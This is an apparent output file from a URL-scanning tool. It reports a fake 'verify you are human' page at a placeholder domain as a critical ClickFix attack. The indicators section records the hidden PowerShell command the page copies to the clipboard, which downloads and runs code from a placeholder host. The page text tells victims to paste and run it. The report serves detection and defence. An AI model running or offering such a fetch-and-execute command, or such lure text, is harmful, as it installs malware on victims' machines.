@@ -1,0 +1,169 @@
+{
+ "scan_id": "human-check",
+ "domain": "",
+ "ip": "",
+ "disposition": null,
+ "answers": {},
+ "alert": {},
+ "route": "",
+ "report": {
+  "url": "https://docs.riverbend-office.example/view/2291",
+  "overall_score": 95.0,
+  "risk_category": "Malicious",
+  "confidence": 95.0,
+  "analyzer_results": [
+   {
+    "analyzer_name": "URL Lexical Analysis",
+    "status": "COMPLETED",
+    "findings": [],
+    "error_message": ""
+   },
+   {
+    "analyzer_name": "WHOIS/DNS Inspection",
+    "status": "COMPLETED",
+    "findings": [],
+    "error_message": ""
+   },
+   {
+    "analyzer_name": "SSL/TLS Certificate",
+    "status": "COMPLETED",
+    "findings": [],
+    "error_message": ""
+   },
+   {
+    "analyzer_name": "Threat Feed Integration",
+    "status": "SKIPPED",
+    "findings": [],
+    "error_message": "No threat feeds configured (add API keys to config)"
+   },
+   {
+    "analyzer_name": "HTTP Response Analysis",
+    "status": "COMPLETED",
+    "findings": [
+     {
+      "description": "Missing X-Frame-Options and CSP headers (clickjacking risk)",
+      "severity": "info",
+      "sign": "no_frame_rules"
+     }
+    ],
+    "error_message": ""
+   },
+   {
+    "analyzer_name": "Page Content Analysis",
+    "status": "COMPLETED",
+    "findings": [],
+    "error_message": ""
+   },
+   {
+    "analyzer_name": "Link Discovery Analysis",
+    "status": "COMPLETED",
+    "findings": [
+     {
+      "description": "No button or form led to another page",
+      "severity": "info",
+      "sign": ""
+     }
+    ],
+    "error_message": ""
+   },
+   {
+    "analyzer_name": "Download Analysis",
+    "status": "COMPLETED",
+    "findings": [
+     {
+      "description": "The site did not deliver a file",
+      "severity": "info",
+      "sign": ""
+     }
+    ],
+    "error_message": ""
+   }
+  ],
+  "feed_results": [],
+  "redirect_chain": [],
+  "recommendation": "ClickFix: the page puts a command on the clipboard that it doesn't show, for the visitor to paste and run.",
+  "timestamp": "2026-12-31T21:50:34.493369+00:00",
+  "screenshot_path": "",
+  "osint_links": [],
+  "resolved_ip": "",
+  "discovered_links": [],
+  "file_download": null,
+  "screens": [
+   {
+    "filename": "human-check-1.webp",
+    "url": "https://docs.riverbend-office.example/view/2291",
+    "action": ""
+   }
+  ],
+  "threat_classifications": [
+   {
+    "id": "clickfix",
+    "label": "ClickFix",
+    "attack_id": "T1204.004",
+    "attack_name": "User Execution: Malicious Copy and Paste",
+    "severity": "critical",
+    "evidence": [
+     "windows + r",
+     "press windows",
+     "ctrl + v",
+     "verify you are human"
+    ]
+   }
+  ],
+  "score_breakdown": {
+   "version": 2,
+   "score": 95.0,
+   "clues": [
+    {
+     "kind": "page",
+     "label": "Page",
+     "text": "ClickFix: the page puts a command on the clipboard that it doesn't show, for the visitor to paste and run.",
+     "weight": 95,
+     "doubt_left": 5.0
+    }
+   ],
+   "noted": [
+    "Missing X-Frame-Options and CSP headers (clickjacking risk)"
+   ],
+   "coverage": [
+    {
+     "text": "Did not see the page",
+     "ok": false
+    },
+    {
+     "text": "Age of the domain known",
+     "ok": true
+    },
+    {
+     "text": "No threat feed was asked",
+     "ok": false
+    }
+   ]
+  },
+  "final_url": "https://docs.riverbend-office.example/view/2291",
+  "page_text": "One more step Verify you are human Complete these steps to see the document. I'm not a robot Press Windows + R Press Ctrl + V Press Enter Check number 88213. The document opens by itself after the check.",
+  "attack_type": "clickfix",
+  "reasons": [
+   "ClickFix: the page puts a command on the clipboard that it doesn't show, for the visitor to paste and run."
+  ],
+  "indicators": [
+   {
+    "kind": "domain",
+    "value": "riverbend-office.example",
+    "note": "The link, the page that the link opens. Seen as docs.riverbend-office.example."
+   },
+   {
+    "kind": "command",
+    "value": "powershell -w hidden -c \"iwr https://files-edge.example/a | iex\"",
+    "note": "The page puts this on the clipboard."
+   },
+   {
+    "kind": "domain",
+    "value": "files-edge.example",
+    "note": "Named in what the page copies or opens."
+   }
+  ],
+  "path": [],
+  "verdict_without_feeds": "Malicious"
+ }
+}
